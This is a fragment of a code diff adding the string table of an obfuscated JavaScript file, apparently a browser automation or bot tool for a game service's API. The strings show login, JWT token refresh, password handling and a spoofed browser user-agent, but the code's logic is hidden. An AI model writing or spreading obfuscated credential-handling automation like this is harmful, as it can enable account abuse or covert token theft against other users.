"stopPropag", 'jojOJ', "toString", "refreshAcc", "none;\n    ", "sh; Intel ", " id\n      ", "_blank", 'error', 'TkKmj', "r: none;\n ", ".12 1.89-2", "        ga", "profiles", "refresh_to", "    ", "Error gett", "-content: ", "2s;\n      ", "    backgr", ";\n    ", "nsform: tr", "   font-we", "         b", "borderColo", "utline: no", " 8px;\n    ", "textConten", "ize: 14px;", "nction() ", "margin", "bottom: 4p", "YcOEJ", " NT 10.0; ", "l=\"current", "  backgrou", "removeChil", "body", "jrMiB", "        fo", "Turkey", "rwBYv", "ctor(\"retu", "Invalid JW", ".12c1.06 0", "5c1.8 1.32", "     width", "llYUh", "les", 'gdom', "om server ", "ldAuz", "ret", "scope", "Denmark", "rcase;\n   ", 'variables', "5c.02-.02.", "Your usern", "clipboard", 'URL', ".07-3.47 8", "checkbox", ".0.4472.12", "getElement", "    border", " 3px;\n    ", "50%);\n    ", "QyTIU", "ror: ", "0;\n       ", "CHBJI", "6 1.89 2.1", "583410vYaNGT", '1.07.56-1.', 'ZgJtQ', "display", "ofiles.", "selected", "jJxkk", 'stener', 'jJAkV', "ADuaE", 'ofiles(reg', "     ", "  font-wei", "h username", 'Show', "XdtAl", 'erredGameI', "Autograph", "socQQ", "5|9|4|7|6", "style", "6px;\n     ", "e\n        ", "          ", "TWTBq", "<path d=\"M", "label", "57-.22-1.1", "Running...", "jDphY", "ubCFZ", "return (fu", "scrollHeig", "fetchProfi", "LaumP", "ss stopped", "referredGa", "aXMCH", "data", 'NegqI', "forEach", "n-bottom: ", "RSbsv", "C17.94 4.7", "text-trans", "botLogin", 'change', 'placeholde', "RIJrV", "svg width=", ": none;\n  ", "Pysoe", "\n        w", "meString", "e-height: ", "ixed;\n    ", "center;\n  ", "24 24\" fil", "dgCOe", "TTVCt", "gzMtU", "Password", "addEventLi", "** on **", "totalCount", "htmlFor", "8.33-.39.7", "670ff;\n   ", "anslateY(-", "12241620AYfKCv", "or: pointe", "ault", "❌ Target u", "size: 11px", "  justify-", "password", '$pageSize:', "ncgcE", "T format", "SCYxe", "Minimize", 'title', "scord.gg/D", "ion: $regi", "mouseenter", "ont-weight", "ZNZWk", "f2;\n      ", 'console', " none;\n   ", 'query', ".89-2.12s.", "padding: 1", "rom the dr", "nts", "rder-color", "ome/91.0.4", ".mspapis.c", "mFCwp", "1;\n    ", "rn this\")(", "\n         ", 'yCSjn', " #36393f;\n", "x;\n       ", 'kDXtd', 'value', "GTGOz", "Id found i", "TZOnT", 'erAgent', "PCUXc", "button", "focus", '24mIVkXz', "GaXfV", "option", "02.01-.03.", "370559tUMOtz", "AtBtx", "split", "receiverPr", "rgba(0, 0,", '/federatio', "Auto Tool", "startsWith", "ing: 16px;", "cvfIU", "headers", "ease;\n    ", "fzsbv", "   right: ", "Win64; x64", "x 24px rgb", "44b;\n     ", "GtCwJ", ") {\n      ", " Next: "];
+  _0x19f620 = function () {
+    return _0x2b7128;
+  };
+  return _0x19f620();
+}
